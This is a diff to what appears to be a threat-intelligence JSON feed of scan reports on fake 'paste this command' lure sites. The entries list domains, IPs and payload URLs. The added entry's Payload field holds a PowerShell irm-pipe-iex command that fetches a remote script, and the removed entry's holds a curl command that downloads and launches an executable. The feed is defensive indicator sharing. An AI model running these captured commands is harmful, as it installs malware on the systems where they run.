@@ -1,5 +1,28 @@
 [
   {
+    "UrlDomain": "arabic-repetitor.ru",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://168.100.11.253:8443/api/1/download.ps1"
+    ],
+    "IP": [
+      "168.100.11.253",
+      "87.236.16.177"
+    ],
+    "Related": [
+      {
+        "IP": "168.100.11.253",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" Ctrl + V...",
+    "ResolvedDownloadUrl": [
+      "https://168.100.11.253:8443/api/1/download.ps1"
+    ],
+    "ReportId": "cmxmkhy4a050l0oml1dkzew12",
+    "ScannedAt": "2026-12-14T01:01:52.549000+00:00"
+  },
+  {
     "UrlDomain": "ec2-18-208-215-155.compute-1.amazonaws.com",
     "DeliveryUrl": [
       "workbrfr.com",
@@ -448,29 +471,5 @@
     ],
     "ReportId": "cmxjquktp06zk0omlpko9kwns",
     "ScannedAt": "2026-12-12T01:36:21.062000+00:00"
-  },
-  {
-    "UrlDomain": "bankruptcyattorney4u.com",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "162.244.93.14"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmxjq2lz506vk0omlgyng8jch",
-    "ScannedAt": "2026-12-12T01:14:36.172000+00:00"
   }
 ]
